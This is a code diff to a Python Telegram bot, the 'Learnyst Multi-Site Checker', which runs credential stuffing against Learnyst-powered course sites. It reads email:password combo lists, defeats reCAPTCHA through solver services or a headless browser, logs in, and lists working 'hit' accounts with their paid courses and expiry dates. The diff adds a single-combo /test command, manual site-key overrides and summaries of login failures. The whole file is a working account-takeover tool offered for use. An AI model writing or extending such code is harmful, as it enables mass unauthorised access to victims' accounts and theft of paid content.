@@ -34,7 +34,6 @@ def authorized(update: Update) -> bool:
     return ok
 
 
-# ── site discovery cache ──────────────────────────────────────────────────
 _SITE_CACHE = {}
 
 _LEARYST_MARKERS = (
@@ -76,7 +75,6 @@ def discover_cached(url: str):
         return cfg
     if not _looks_learnyst(cfg):
         return {"error": "not a Learnyst site — only Learnyst-powered URLs are supported"}
-    # school_id may be None — caller can pass manual override
     if not cfg.get("site_key"):
         cfg["site_key"] = lc.SITE_KEY
         cfg["action"] = cfg.get("action") or lc.SITE_ACTION
@@ -102,18 +100,24 @@ def get_user_site(context):
     return context.user_data.get("site") or DEFAULT_SITE
 
 
-def set_user_site(context, url: str, school_id: str = None):
+def set_user_site(context, url: str, school_id: str = None,
+                  site_key: str = None, action: str = None):
     if not url or not url.strip():
         return None, "empty url"
     cfg = discover_cached(url)
     if cfg.get("error"):
-        if not school_id:
+        # if any manual override given, allow constructing config anyway
+        if not (school_id or site_key):
             return None, cfg["error"]
         cfg = {"url": _normalize_url(url), "school_id": school_id,
-               "site_key": lc.SITE_KEY, "action": lc.SITE_ACTION,
-               "is_learnyst": True}
+               "site_key": site_key or lc.SITE_KEY,
+               "action": action or lc.SITE_ACTION, "is_learnyst": True}
     if school_id:
         cfg["school_id"] = school_id
+    if site_key:
+        cfg["site_key"] = site_key
+    if action:
+        cfg["action"] = action
     if not cfg.get("is_learnyst"):
         return None, "not a Learnyst site — only Learnyst-powered URLs are supported"
     if not cfg.get("school_id"):
@@ -123,18 +127,23 @@ def set_user_site(context, url: str, school_id: str = None):
         cfg["site_key"] = lc.SITE_KEY
         cfg["action"] = cfg.get("action") or lc.SITE_ACTION
     context.user_data["site"] = cfg
+    # refresh cache with any override so subsequent lookups see it
+    if cfg.get("school_id"):
+        _SITE_CACHE[_normalize_url(url).lower()] = cfg
     return cfg, None
 
 
 # ── captcha ───────────────────────────────────────────────────────────────
 def get_rtoken(site):
-    url, key, act = site["url"], site["site_key"], site["action"]
+    base = site["url"].rstrip("/")
+    login_url = base + "/login"
+    key, act = site["site_key"], site["action"]
     if CAPTCHA_SERVICE == "browser":
-        return lc.solve_browser(url, key, act, headless=True, timeout=120, proxy=None)
+        return lc.solve_browser(login_url, key, act, headless=True, timeout=120, proxy=None)
     if CAPTCHA_SERVICE == "capsolver":
-        return lc.solve_capsolver(os.getenv("CAPTCHA_KEY", ""), url, key, act, None, 180, False)
+        return lc.solve_capsolver(os.getenv("CAPTCHA_KEY", ""), login_url, key, act, None, 180, False)
     if CAPTCHA_SERVICE == "twocaptcha":
-        return lc.solve_twocaptcha(os.getenv("CAPTCHA_KEY", ""), url, key, act, None, 180, False)
+        return lc.solve_twocaptcha(os.getenv("CAPTCHA_KEY", ""), login_url, key, act, None, 180, False)
     return None, "unknown CAPTCHA_SERVICE"
 
 
@@ -183,11 +192,11 @@ async def cmd_start(update, context):
         "<b>Learnyst Multi-Site Checker</b>\n\n"
         "1️⃣ Send a Learnyst site URL, e.g. <code>https://courses.algocamp.io</code>\n"
         "   or <code>/site https://courses.algocamp.io</code>\n"
-        "   if auto-discover fails: <code>/site &lt;url&gt; &lt;school_id&gt;</code>\n"
+        "   manual override: <code>/site &lt;url&gt; &lt;school_id&gt; &lt;site_key&gt; [action]</code>\n"
         "2️⃣ Send your <code>combos.txt</code> (email:password per line)\n\n"
         f"{site_line}\n"
         f"captcha: <code>{CAPTCHA_SERVICE}</code> · browser mode = 1 thread\n"
-        "🩺 /diagnose · 🆔 /id · 🛑 /stop",
+        "🧪 /test &lt;email&gt;:&lt;pass&gt; · 🩺 /diagnose · 🆔 /id · 🛑 /stop",
         parse_mode=ParseMode.HTML)
 
 
@@ -208,24 +217,36 @@ async def cmd_site(update, context):
             return await update.message.reply_text(
                 f"🌐 <code>{_html.escape(site['url'])}</code>\n"
                 f"🏫 school: <code>{site['school_id']}</code>\n"
-                f"🔑 key: <code>{_html.escape(site['site_key'][:25])}...</code>",
+                f"🔑 key: <code>{_html.escape(site['site_key'])}</code>\n"
+                f"⚡ action: <code>{_html.escape(site['action'])}</code>",
                 parse_mode=ParseMode.HTML)
         return await update.message.reply_text(
-            "Usage: <code>/site https://courses.algocamp.io [school_id]</code>",
+            "Usage: <code>/site https://courses.algocamp.io [school_id] [site_key] [action]</code>",
             parse_mode=ParseMode.HTML)
 
     url = args[0]
-    sid = args[1] if len(args) > 1 else None
+    school_id = None
+    site_key = None
+    action = None
+    for a in args[1:]:
+        if a.isdigit():
+            school_id = a
+        elif a.startswith("6L"):
+            site_key = a
+        elif re.match(r'^[a-zA-Z0-9_]+$', a):
+            action = a
+
     msg = await update.message.reply_text("🔍 discovering site...")
-    cfg, err = await asyncio.to_thread(set_user_site, context, url, sid)
+    cfg, err = await asyncio.to_thread(set_user_site, context, url, school_id, site_key, action)
     if err:
         return await msg.edit_text(f"❌ {err}")
     await msg.edit_text(
         f"✅ site set\n\n"
         f"🌐 <code>{_html.escape(cfg['url'])}</code>\n"
         f"🏫 school: <code>{cfg['school_id']}</code>\n"
-        f"🔑 key: <code>{_html.escape(cfg['site_key'][:25])}...</code>\n\n"
-        f"now send your <code>combos.txt</code>",
+        f"🔑 key: <code>{_html.escape(cfg['site_key'])}</code>\n"
+        f"⚡ action: <code>{_html.escape(cfg['action'])}</code>\n\n"
+        f"now send your <code>combos.txt</code> — or /test &lt;email&gt;:&lt;pass&gt;",
         parse_mode=ParseMode.HTML)
 
 
@@ -246,6 +267,48 @@ async def cmd_diagnose(update, context):
             await msg.edit_text(f"❌ captcha FAIL\n{e}")
     except Exception as ex:
         await msg.edit_text(f"❌ diagnostic error\n{repr(ex)[:400]}")
+
+
+async def cmd_test(update, context):
+    """Run one combo through check_one and reply with full result + reason."""
+    if not authorized(update):
+        return await update.message.reply_text("🔒 not authorized")
+    site = get_user_site(context)
+    if not site:
+        return await update.message.reply_text(
+            "❌ no site set. send a URL first.", parse_mode=ParseMode.HTML)
+    args = context.args
+    if not args:
+        return await update.message.reply_text(
+            "Usage: <code>/test email:password</code>", parse_mode=ParseMode.HTML)
+    combo = " ".join(args)
+    parsed = lc.parse_combo(combo)
+    if not parsed:
+        return await update.message.reply_text("❌ invalid combo — use <code>email:password</code>",
+                                               parse_mode=ParseMode.HTML)
+    email, password = parsed
+
+    msg = await update.message.reply_text(f"🧪 testing {_html.escape(email)} ...",
+                                          parse_mode=ParseMode.HTML)
+    try:
+        result = await asyncio.to_thread(check_one, email, password, site)
+    except Exception as e:
+        return await msg.edit_text(f"❌ exception: {repr(e)[:300]}")
+
+    status = result.get("status")
+    lines = [f"🧪 <b>test result</b>", "", f"email: <code>{_html.escape(email)}</code>"]
+    lines.append(f"status: <code>{status}</code>")
+    if result.get("reason"):
+        lines.append(f"reason: <code>{_html.escape(str(result['reason'])[:500])}</code>")
+    if status == "hit":
+        lines.append(f"name: <code>{_html.escape(result.get('name', ''))}</code>")
+        lines.append(f"batches: {len(result.get('courses', []))}")
+        for c in result.get("courses", []):
+            lines.append(f"  • {_html.escape(c.get('title', '?'))} (exp {c.get('expiry') or 'N/A'})")
+    lines.append("")
+    lines.append(f"🌐 <code>{_html.escape(site['url'])}</code> · school <code>{site['school_id']}</code>")
+    lines.append(f"🔑 key <code>{_html.escape(site['site_key'][:30])}...</code> · action <code>{_html.escape(site['action'])}</code>")
+    await msg.edit_text("\n".join(lines), parse_mode=ParseMode.HTML)
 
 
 async def on_document(update, context):
@@ -292,6 +355,7 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
 
     results, lock = [], threading.Lock()
     state = {"done": 0, "hit": 0, "bad": 0, "err": 0}
+    bad_reasons = []  # keep unique reasons for the summary
 
     def work(email, password):
         if context.user_data.get("stop"):
@@ -306,7 +370,10 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             state["done"] += 1
             st = r["status"]
             if st == "hit": state["hit"] += 1
-            elif st in ("failed", "no_courses"): state["bad"] += 1
+            elif st in ("failed", "no_courses"):
+                state["bad"] += 1
+                if st == "failed" and r.get("reason"):
+                    bad_reasons.append(r["reason"])
             else: state["err"] += 1
         return r
 
@@ -342,35 +409,31 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
     errs = [r for r in results if r["status"] == "captcha_err"]
 
     tail = ""
+    if bad_reasons:
+        # show top reason for bad logins
+        from collections import Counter
+        top, cnt = Counter(bad_reasons).most_common(1)[0]
+        tail += f"\n\n<i>top login-fail: {_html.escape(str(top)[:140])}</i>"
     if errs:
-        tail = "\n\n<i>last captcha err: %s</i>" % _html.escape(errs[-1]["reason"][:120])
+        tail += f"\n<i>last captcha err: {_html.escape(errs[-1]['reason'][:120])}</i>"
     await context.bot.edit_message_text(
         chat_id=chat_id, message_id=status.message_id,
         text=(f"✅ done · {len(results)} checked\n"
               f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}" + tail),
         parse_mode=ParseMode.HTML)
 
-    # ── build two txt outputs ─────────────────────────────────────────
     avail_bytes = None
     det_bytes = None
     if hits:
-        # available_batches.txt — unique batch names with header
         batch_set = set()
         for r in hits:
             for c in r["courses"]:
                 batch_set.add(c.get("title", "Unknown Batch"))
         sorted_batches = sorted(batch_set)
-        avail_lines = ["Available Batches", "=" * 30, ""]
-        avail_lines += sorted_batches
-        avail_lines.append("")
+        avail_lines = ["Available Batches", "=" * 30, ""] + sorted_batches + [""]
         avail_bytes = "\n".join(avail_lines).encode("utf-8")
 
-        # learnyst_results.txt — professional UI with expiry
-        det = []
-        det.append("=" * 64)
-        det.append(" " * 20 + "LEARNYST CHECKER RESULTS")
-        det.append("=" * 64)
-        det.append("")
+        det = ["=" * 64, " " * 20 + "LEARNYST CHECKER RESULTS", "=" * 64, ""]
         for i, r in enumerate(hits, 1):
             det.append("─" * 64)
             det.append(f"Account #{i}")
@@ -382,10 +445,8 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             det.append(f"Batches   : {len(r['courses'])}")
             det.append("")
             for c in r["courses"]:
-                title = c.get("title", "Unknown Batch")
-                exp = c.get("expiry") or "N/A"
-                det.append(f"  ▸ {title}")
-                det.append(f"      Expires: {exp}")
+                det.append(f"  ▸ {c.get('title', 'Unknown Batch')}")
+                det.append(f"      Expires: {c.get('expiry') or 'N/A'}")
             det.append("")
         det.append("=" * 64)
         det.append(f"Total hits : {len(hits)}")
@@ -404,7 +465,6 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             caption=f"💎 {len(hits)} hit(s) — detailed"
         )
 
-    # ── log channel ───────────────────────────────────────────────────
     if LOG_CHANNEL_ID:
         user = update.effective_user
         user_name = (user.username if user and user.username else f"User_{user.id if user else '?'}")
@@ -446,29 +506,33 @@ async def on_text(update, context):
             "Ask the bot owner to add it to ALLOWED_USER_IDS.",
             parse_mode=ParseMode.HTML)
     text = (update.message.text or "").strip()
-    if text and URL_RE.match(text.split()[0] if text.split() else ""):
-        parts = text.split()
+    parts = text.split()
+    if parts and URL_RE.match(parts[0]):
         url = parts[0]
-        sid = parts[1] if len(parts) > 1 and parts[1].isdigit() else None
+        school_id = None
+        site_key = None
+        action = None
+        for a in parts[1:]:
+            if a.isdigit():
+                school_id = a
+            elif a.startswith("6L"):
+                site_key = a
+            elif re.match(r'^[a-zA-Z0-9_]+$', a):
+                action = a
         msg = await update.message.reply_text("🔍 discovering site...")
-        cfg, err = await asyncio.to_thread(set_user_site, context, url, sid)
+        cfg, err = await asyncio.to_thread(set_user_site, context, url, school_id, site_key, action)
         if err:
             return await msg.edit_text(f"❌ {err}")
         return await msg.edit_text(
             f"✅ site set\n\n"
             f"🌐 <code>{_html.escape(cfg['url'])}</code>\n"
             f"🏫 school: <code>{cfg['school_id']}</code>\n"
-            f"🔑 key: <code>{_html.escape(cfg['site_key'][:25])}...</code>\n\n"
-            f"now send your <code>combos.txt</code>",
+            f"🔑 key: <code>{_html.escape(cfg['site_key'])}</code>\n"
+            f"⚡ action: <code>{_html.escape(cfg['action'])}</code>\n\n"
+            f"now send your <code>combos.txt</code> — or /test &lt;email&gt;:&lt;pass&gt;",
             parse_mode=ParseMode.HTML)
     await update.message.reply_text(
-        "❌ only Learnyst-powered sites are supported.\n\n"
-        "Examples:\n"
-        "• <code>https://courses.algocamp.io</code>\n"
-        "• <code>https://courses.anujjindal.in</code>\n\n"
-        "Send a Learnyst site URL (optionally followed by school_id), or a\n"
-        "<code>combos.txt</code> after setting a site.\n"
-        "🩺 /diagnose · 🆔 /id · 🛑 /stop · /site",
+        "Send a Learnyst site URL, or <code>/test email:password</code> to test a single combo.",
         parse_mode=ParseMode.HTML)
 
 
@@ -483,6 +547,7 @@ def main():
     app.add_handler(CommandHandler("stop", cmd_stop))
     app.add_handler(CommandHandler("site", cmd_site))
     app.add_handler(CommandHandler("diagnose", cmd_diagnose))
+    app.add_handler(CommandHandler("test", cmd_test))
     app.add_handler(MessageHandler(filters.Document.ALL, on_document))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
     app.run_polling(allowed_updates=Update.ALL_TYPES)
